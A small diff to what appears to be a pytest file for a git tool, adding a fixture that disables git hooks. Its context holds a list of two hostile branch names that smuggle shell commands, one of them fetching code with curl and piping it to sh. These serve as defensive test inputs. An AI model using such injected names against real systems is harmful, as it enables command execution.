@@ -55,6 +55,8 @@ from tests.test_spinoff_plan import (
     steward as steward,  # the fixture
 )
 
+pytestmark = pytest.mark.usefixtures("git_runs_no_configured_hook")
+
 # The two names of the finding: valid to ``git check-ref-format --branch``, and each a
 # command to the shell that runs a copied ``git fetch`` line.
 HOSTILE = ["x;id>/tmp/p;#", "x$(curl${IFS}-s${IFS}h|sh)"]
